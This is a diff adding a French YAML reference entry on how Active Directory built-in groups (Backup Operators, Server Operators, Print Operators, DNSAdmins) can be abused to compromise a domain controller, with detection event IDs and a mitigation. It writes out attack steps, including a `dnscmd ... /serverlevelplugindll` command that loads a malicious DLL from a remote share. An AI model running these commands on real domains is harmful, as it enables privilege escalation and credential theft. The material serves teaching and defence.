@@ -1,0 +1,52 @@
+nom: "Groupes intégrés"
+accroche: >
+  Certains groupes intégrés semblent anodins et ouvrent la porte du domaine : Backup Operators lit
+  la base du DC, Server Operators pilote ses services, Print Operators charge des pilotes. Les
+  vider vaut une chasse aux failles.
+diagramme:
+  titre: Groupes intégrés — les portes arrière du DC
+  description: >
+    Séquence d'un abus de groupes intégrés : l'attaquant membre de Backup Operators lit la base via
+    wbadmin, ou membre de Server Operators réécrit le binaire d'un service, puis extrait les hashes
+    et ouvre une session administrateur.
+  acteurs:
+    - {id: A, nom: Attaquant, sous: "membre du groupe", tag: OPS, type: input}
+    - {id: DC, nom: "Contrôleur AD", sous: "cible", tag: KDC, type: backend}
+    - {id: SRV, nom: SRV01, sous: "cible · cifs", tag: CIBLE, type: cible}
+  légende:
+    butin: "Session administrateur"
+    locale: "Extraction"
+  etapes:
+    - etape: 1
+      note: "deux groupes intégrés, deux mécaniques"
+      fragment:
+        operateur: ALT
+        acteurs: [A, DC]
+        gardes: ["[Backup Operators]", "[Server Operators]"]
+        regions:
+          - [{etape: 2, de: A, a: DC, message: "WBADMIN · NTDS.DIT", note: "SeBackupPrivilege : lecture de la base du DC avec wbadmin ou robocopy /B"}]
+          - [{etape: 3, de: A, a: DC, message: "SC CONFIG · BINPATH", note: "Server Operators : réécriture du binaire d'un service du DC, puis démarrage"}]
+    - {etape: 4, local: A, message: "EXTRAIRE LES HASHES", note: "la base ou la session SYSTEM donne les hashes du domaine"}
+    - {etape: 5, de: A, a: SRV, message: "CIFS · ADMIN", type: butin, note: "ouverture de session avec le hash de l'administrateur"}
+sections:
+  - titre: Pourquoi ça marche
+    texte: >
+      Ces groupes héritent de privilèges et de droits d'ouverture de session sur les contrôleurs de
+      domaine : ils sont Tier 0, mais rarement surveillés comme tels.
+    points:
+      - "**Backup Operators** : `SeBackupPrivilege` partout, `ntds.dit` tombe."
+      - "**Server Operators** : contrôle des services des DC — binaire réécrit, service démarré, SYSTEM."
+      - "**Print Operators** : `SeLoadDriverPrivilege` sur les DC — pilote malveillant."
+      - "**DNSAdmins** : `dnscmd /config /serverlevelplugindll` — une DLL chargée par le service DNS du DC."
+      - "**Hyper-V Administrators** : lecture de la mémoire des VM — dump d'un DC virtuel."
+  - titre: Pour mémoire
+    points:
+      - "**Account Operators** ne touche pas aux comptes protégés (AdminSDHolder les en exclut) : c'est l'exception à connaître."
+  - titre: Comment le détecter
+    points:
+      - "**4728** / **4756** sur ces groupes ; **4624** sur un DC pour un compte de ces groupes."
+      - "**Parade** : les vider, les surveiller comme Domain Admins."
+  - titre: Outils
+    points:
+      - "PowerView `Get-DomainGroupMember -Identity \"Backup Operators\" -Recurse`"
+      - "`dnscmd dc01.domaine.lab /config /serverlevelplugindll \\\\hôte\\mal.dll`"
